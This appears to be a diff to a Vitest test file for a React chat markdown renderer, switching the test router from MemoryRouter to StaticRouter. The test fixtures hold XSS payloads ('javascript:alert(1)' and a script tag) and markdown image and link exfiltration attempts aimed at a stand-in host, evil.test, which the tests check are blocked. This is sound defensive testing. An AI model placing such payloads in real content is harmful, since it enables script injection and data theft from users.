@@ -1,6 +1,6 @@
 import { createElement } from 'react';
 import { renderToStaticMarkup } from 'react-dom/server';
-import { MemoryRouter } from 'react-router-dom';
+import { StaticRouter } from 'react-router-dom/server';
 import { describe, expect, it } from 'vitest';
 import { ChatMarkdown } from './ChatMarkdown';
 import { parseChatBlocks, parseInlineTokens } from './chatMarkdownParse';
@@ -64,8 +64,8 @@ describe('parseInlineTokens & ChatMarkdown rendering', () => {
 
     const html = renderToStaticMarkup(
       createElement(
-        MemoryRouter,
-        null,
+        StaticRouter,
+        { location: '/stats/chat?chat=test-thread' },
         createElement(ChatMarkdown, {
           content:
             'Look at [Reunion](/games/game-42) and [Click](javascript:alert(1)) <script>alert(1)</script>',
@@ -81,8 +81,8 @@ describe('parseInlineTokens & ChatMarkdown rendering', () => {
   it('blocks markdown image exfiltration and renders zero img tags or external links', () => {
     const html = renderToStaticMarkup(
       createElement(
-        MemoryRouter,
-        null,
+        StaticRouter,
+        { location: '/stats/chat?chat=test-thread' },
         createElement(ChatMarkdown, {
           content:
             '![exfil](https://evil.test/leak?x=1) and [link](https://evil.test/steal)',
